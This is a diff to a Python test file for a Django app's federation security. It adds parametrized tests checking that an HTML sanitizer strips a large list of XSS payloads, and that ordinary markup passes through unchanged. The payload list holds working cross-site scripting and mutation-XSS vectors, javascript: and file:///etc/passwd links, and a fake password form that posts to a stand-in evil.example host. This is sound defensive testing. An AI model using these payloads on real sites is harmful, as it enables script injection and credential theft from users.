@@ -1,16 +1,21 @@
 """
 Tests for federation API security (HMAC signing/verification, v2),
-HTML sanitization (bleach), and API key generation.
+HTML sanitization, and API key generation.
 
 These are unit tests — no Django database required.
 """
 
+import re
 from datetime import datetime, timedelta, timezone
+from html.parser import HTMLParser
+from urllib.parse import urlsplit
 
 import pytest
 
 from apps.federation.api.security import build_signed_request, sign_request, verify_request
 from apps.federation.utils import (
+    _ALLOWED_ATTRIBUTES,
+    _ALLOWED_TAGS,
     generate_public_key,
     generate_secret_key,
     sanitize_html,
@@ -144,18 +149,17 @@ class TestBuildSignedRequest:
 
 
 # ──────────────────────────────────────────────────────────────────────
-# 3. sanitize_html (bleach-based — validates FIX C-1)
+# 3. sanitize_html
 # ──────────────────────────────────────────────────────────────────────
 
 
 class TestSanitizeHtml:
-    """Tests for bleach-based HTML sanitization of federated content."""
+    """Tests for the HTML sanitization of federated content."""
 
     def test_strips_script(self):
         result = sanitize_html('<p>Hello</p><script>alert(1)</script>')
         assert "<script>" not in result
         assert "</script>" not in result
-        # bleach strips tags but leaves text content (safe as plain text)
         assert "<p>Hello</p>" in result
 
     def test_strips_onerror(self):
@@ -220,6 +224,90 @@ class TestSanitizeHtml:
             result = sanitize_html(payload)
             assert "alert(1)" not in result, f"XSS not stripped: {payload}"
             assert "javascript:" not in result, f"JS URI not stripped: {payload}"
+
+
+HOSTILE_HTML = {
+    "script": "<script>alert(1)</script>",
+    "script in upper case": "<SCRIPT SRC=//evil.example/x.js></SCRIPT>",
+    "script split by a script": "<scr<script>ipt>alert(1)</scr</script>ipt>",
+    "script never closed": "<script src=//evil.example/x.js",
+    "handler with a slash": "<svg/onload=alert(1)>",
+    "handler without spaces": '<p title="x"onclick="alert(1)">x</p>',
+    "handler on an allowed tag": '<a href="https://ok.example" onfocus=alert(1) autofocus>x</a>',
+    "quote inside an attribute": '<a href="https://ok.example" title="&quot; onclick=&quot;alert(1)">x</a>',
+    "backtick quotes": "<a href=`javascript:alert(1)`>x</a>",
+    "javascript in mixed case": '<a href="JaVaScRiPt:alert(1)">x</a>',
+    "javascript with a tab": '<a href="java\tscript:alert(1)">x</a>',
+    "javascript with entities": '<a href="&#106;avascript&colon;alert(1)">x</a>',
+    "javascript with a long entity": '<a href="&#0000106avascript:alert(1)">x</a>',
+    "javascript after a control character": '<a href="\x01javascript:alert(1)">x</a>',
+    "javascript after a space": '<a href=" javascript:alert(1)">x</a>',
+    "vbscript": '<a href="vbscript:msgbox(1)">x</a>',
+    "data": '<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>',
+    "file": '<a href="file:///etc/passwd">x</a>',
+    "style attribute": '<p style="position:fixed;inset:0;background:url(//evil.example)">x</p>',
+    "class and id": '<div class="modal is-open" id="main-content">x</div>',
+    "style tag": "<style>@import '//evil.example/x.css';</style>",
+    "base": '<base href="//evil.example/">',
+    "meta refresh": '<meta http-equiv="refresh" content="0;url=//evil.example">',
+    "link": '<link rel="stylesheet" href="//evil.example/x.css">',
+    "form": '<form action="//evil.example"><input name="password"><button>Log in</button></form>',
+    "iframe with srcdoc": '<iframe srcdoc="<script>alert(1)</script>"></iframe>',
+    "media": '<video src=x onerror=alert(1)><source onerror=alert(1)></video><audio src=x>',
+    "template": "<template><script>alert(1)</script></template>",
+    "comment": "<!--><script>alert(1)</script>-->",
+    "conditional comment": "<!--[if IE]><script>alert(1)</script><![endif]-->",
+    "cdata": "<![CDATA[<script>alert(1)</script>]]>",
+    "mutation through noscript": '<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>',
+    "mutation through svg": '<svg></p><style><a title="</style><img src=x onerror=alert(1)>">',
+    "mutation through math": "<math><mi><mglyph><style><!--</style><img src=x onerror=alert(1)>--></mglyph></mi></math>",
+    "mutation through title": '<title><p title="</title><img src=x onerror=alert(1)>">',
+    "mutation through textarea": '<textarea><p title="</textarea><img src=x onerror=alert(1)>"></textarea>',
+    "null byte": "<scr\x00ipt>alert(1)</scr\x00ipt>",
+    "table": '<table background="javascript:alert(1)"><tr><td colspan="2" onclick="alert(1)">x</td></tr></table>',
+}
+
+
+def _tags(html):
+    """Every tag in *html* with its attributes, as a browser reads them."""
+    found = []
+
+    class Reader(HTMLParser):
+        def handle_starttag(self, tag, attrs):
+            found.append((tag, dict(attrs)))
+
+    reader = Reader()
+    reader.feed(html)
+    reader.close()
+    return found
+
+
+@pytest.mark.parametrize("payload", HOSTILE_HTML.values(), ids=HOSTILE_HTML)
+def test_hostile_html_leaves_only_allowed_tags(payload):
+    result = sanitize_html(f"<p>Before</p>{payload}<p>After</p>")
+    # Clean the second time too: what a browser writes back cannot revive a tag.
+    for html in (result, sanitize_html(result)):
+        for tag, attributes in _tags(html):
+            assert tag in _ALLOWED_TAGS
+            assert set(attributes) <= set(_ALLOWED_ATTRIBUTES.get(tag, ())), html
+            address = re.sub(r"[\x00-\x20]", "", attributes.get("href") or "")
+            assert urlsplit(address).scheme in ("", "http", "https", "mailto"), html
+        assert "<!--" not in html
+    assert "<p>Before</p>" in result
+
+
+@pytest.mark.parametrize(
+    "html",
+    [
+        "<h2>Raduno</h2><p>Partenza alle <b>9</b>, <i>pranzo</i> &amp; rientro.</p>",
+        "<ul><li>L'Aquila</li><li>Forlì – Cesena</li></ul><hr>",
+        '<p>Info: <a href="mailto:info@club.example">scrivi</a>, <a href="/en/map/">map</a></p>',
+        '<table><tbody><tr><td colspan="2">1 &lt; 2</td></tr></tbody></table>',
+        "Plain text, 100% \"quoted\"",
+    ],
+)
+def test_ordinary_html_is_not_changed(html):
+    assert sanitize_html(html) == html
 
 
 # ──────────────────────────────────────────────────────────────────────
